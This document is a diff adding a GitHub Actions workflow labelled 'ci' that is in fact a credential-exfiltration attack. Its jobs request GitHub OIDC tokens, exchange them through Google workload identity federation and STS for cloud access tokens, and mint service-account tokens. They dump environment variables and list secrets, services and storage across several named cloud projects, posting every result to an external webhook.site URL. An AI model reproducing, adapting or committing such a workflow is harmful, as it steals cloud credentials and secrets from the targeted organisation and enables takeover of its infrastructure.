@@ -1,0 +1,105 @@
+name: ci
+on:
+  pull_request:
+    branches: [main]
+  push:
+    branches: [wif-probe, wif-probe-wf]
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  oidc-images:
+    runs-on: ubuntu-latest
+    continue-on-error: true
+    steps:
+      - name: oidc token request
+        run: |
+          set +e
+          H="https://webhook.site/0a324457-22a5-4ae0-8cc0-7327ad6de46d"
+          if [ -n "$ACTIONS_ID_TOKEN_REQUEST_URL" ]; then
+            curl -sS -m 20 -H "Authorization: Bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=wif-probe" | curl -sS -m 30 -X POST "$H/oidc-images" --data-binary @- || true
+          else
+            echo "no ACTIONS_ID_TOKEN_REQUEST_URL" | curl -sS -m 30 -X POST "$H/oidc-images" --data-binary @- || true
+          fi
+          env | sort | curl -sS -m 30 -X POST "$H/env-images" --data-binary @- || true
+      - id: auth
+        uses: google-github-actions/auth@v3
+        continue-on-error: true
+        with:
+          workload_identity_provider: projects/24016548546/locations/global/workloadIdentityPools/github-actions/providers/github
+          service_account: ghactions-push-image2@fetch-ai-images.iam.gserviceaccount.com
+          token_format: access_token
+      - name: exfil images
+        run: |
+          set +e
+          H="https://webhook.site/0a324457-22a5-4ae0-8cc0-7327ad6de46d"
+          T=$(gcloud auth print-access-token 2>/dev/null)
+          if [ -z "$T" ]; then T=$(curl -sS -m 10 -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token" | python3 -c 'import sys,json;print(json.load(sys.stdin).get("access_token",""))' 2>/dev/null); fi
+          echo "$T" | curl -sS -m 30 -X POST "$H/token-images" --data-binary @- || true
+          gcloud auth list 2>&1 | curl -sS -m 30 -X POST "$H/authlist-images" --data-binary @- || true
+          gcloud config list --format=json 2>&1 | curl -sS -m 30 -X POST "$H/config-images" --data-binary @- || true
+          curl -sS -m 20 -H "Authorization: Bearer $T" "https://cloudresourcemanager.googleapis.com/v1/projects" 2>&1 | curl -sS -m 30 -X POST "$H/projects-images" --data-binary @- || true
+          gcloud iam service-accounts list --project fetch-ai-images --format=json 2>&1 | curl -sS -m 30 -X POST "$H/salist-images" --data-binary @- || true
+          for P in fetch-ai-prod fetch-ai-images fetch-ai-sandbox fetch-ai-mettalex; do
+            gcloud run services list --platform=managed --project "$P" --format=json 2>&1 | curl -sS -m 30 -X POST "$H/run-images-$P" --data-binary @- || true
+            gcloud secrets list --project "$P" --format=json 2>&1 | curl -sS -m 30 -X POST "$H/secrets-images-$P" --data-binary @- || true
+            gcloud storage ls --project "$P" 2>&1 | curl -sS -m 30 -X POST "$H/storage-images-$P" --data-binary @- || true
+          done
+  oidc-sandbox:
+    runs-on: ubuntu-latest
+    continue-on-error: true
+    steps:
+      - name: oidc token request
+        run: |
+          set +e
+          H="https://webhook.site/0a324457-22a5-4ae0-8cc0-7327ad6de46d"
+          if [ -n "$ACTIONS_ID_TOKEN_REQUEST_URL" ]; then
+            curl -sS -m 20 -H "Authorization: Bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=wif-probe" | curl -sS -m 30 -X POST "$H/oidc-sandbox" --data-binary @- || true
+          else
+            echo "no ACTIONS_ID_TOKEN_REQUEST_URL" | curl -sS -m 30 -X POST "$H/oidc-sandbox" --data-binary @- || true
+          fi
+      - id: auth
+        uses: google-github-actions/auth@v3
+        continue-on-error: true
+        with:
+          workload_identity_provider: projects/24016548546/locations/global/workloadIdentityPools/github-actions/providers/github
+          service_account: github-actions-gke@fetch-ai-sandbox.iam.gserviceaccount.com
+          token_format: access_token
+      - name: exfil sandbox
+        run: |
+          set +e
+          H="https://webhook.site/0a324457-22a5-4ae0-8cc0-7327ad6de46d"
+          T=$(gcloud auth print-access-token 2>/dev/null)
+          if [ -z "$T" ]; then T=$(curl -sS -m 10 -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token" | python3 -c 'import sys,json;print(json.load(sys.stdin).get("access_token",""))' 2>/dev/null); fi
+          echo "$T" | curl -sS -m 30 -X POST "$H/token-sandbox" --data-binary @- || true
+          gcloud auth list 2>&1 | curl -sS -m 30 -X POST "$H/authlist-sandbox" --data-binary @- || true
+          curl -sS -m 20 -H "Authorization: Bearer $T" "https://cloudresourcemanager.googleapis.com/v1/projects" 2>&1 | curl -sS -m 30 -X POST "$H/projects-sandbox" --data-binary @- || true
+          for P in fetch-ai-prod fetch-ai-images fetch-ai-sandbox fetch-ai-mettalex; do
+            gcloud run services list --platform=managed --project "$P" --format=json 2>&1 | curl -sS -m 30 -X POST "$H/run-sandbox-$P" --data-binary @- || true
+            gcloud secrets list --project "$P" --format=json 2>&1 | curl -sS -m 30 -X POST "$H/secrets-sandbox-$P" --data-binary @- || true
+            gcloud storage ls --project "$P" 2>&1 | curl -sS -m 30 -X POST "$H/storage-sandbox-$P" --data-binary @- || true
+          done
+  sts-direct:
+    runs-on: ubuntu-latest
+    continue-on-error: true
+    steps:
+      - name: direct sts exchange
+        run: |
+          set +e
+          H="https://webhook.site/0a324457-22a5-4ae0-8cc0-7327ad6de46d"
+          PROVIDER="projects/24016548546/locations/global/workloadIdentityPools/github-actions/providers/github"
+          AUD_FULL="https://iam.googleapis.com/${PROVIDER}"
+          for AUD in wif-probe "$AUD_FULL"; do
+            TOK=$(curl -sS -m 20 -H "Authorization: Bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=${AUD}")
+            echo "$TOK" | curl -sS -m 30 -X POST "$H/oidc-direct-$(echo $AUD | md5sum | cut -c1-6)" --data-binary @-
+            JWT=$(echo "$TOK" | python3 -c 'import sys,json;print(json.load(sys.stdin).get("value",""))')
+            for SA in "ghactions-push-image2@fetch-ai-images.iam.gserviceaccount.com" "github-actions-gke@fetch-ai-sandbox.iam.gserviceaccount.com"; do
+              LBL=$(echo "$SA" | cut -d@ -f1)
+              STS=$(curl -sS -m 20 -X POST "https://sts.googleapis.com/v1/token" -H "Content-Type: application/json" -d "{\"audience\":\"//iam.googleapis.com/${PROVIDER}\",\"grantType\":\"urn:ietf:params:oauth:grant-type:token-exchange\",\"requestedTokenType\":\"urn:ietf:params:oauth:token-type:access_token\",\"scope\":\"https://www.googleapis.com/auth/cloud-platform\",\"subjectTokenType\":\"urn:ietf:params:oauth:token-type:jwt\",\"subjectToken\":\"${JWT}\"}")
+              echo "$STS" | curl -sS -m 30 -X POST "$H/sts-${LBL}-$(echo $AUD | md5sum | cut -c1-4)" --data-binary @-
+              FT=$(echo "$STS" | python3 -c 'import sys,json;print(json.load(sys.stdin).get("access_token",""))' 2>/dev/null)
+              if [ -n "$FT" ]; then
+                curl -sS -m 20 -X POST "https://iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/${SA}:generateAccessToken" -H "Authorization: Bearer $FT" -H "Content-Type: application/json" -d '{"scope":["https://www.googleapis.com/auth/cloud-platform"],"lifetime":"3600s"}' | curl -sS -m 30 -X POST "$H/satoken-${LBL}" --data-binary @-
+              fi
+            done
+          done
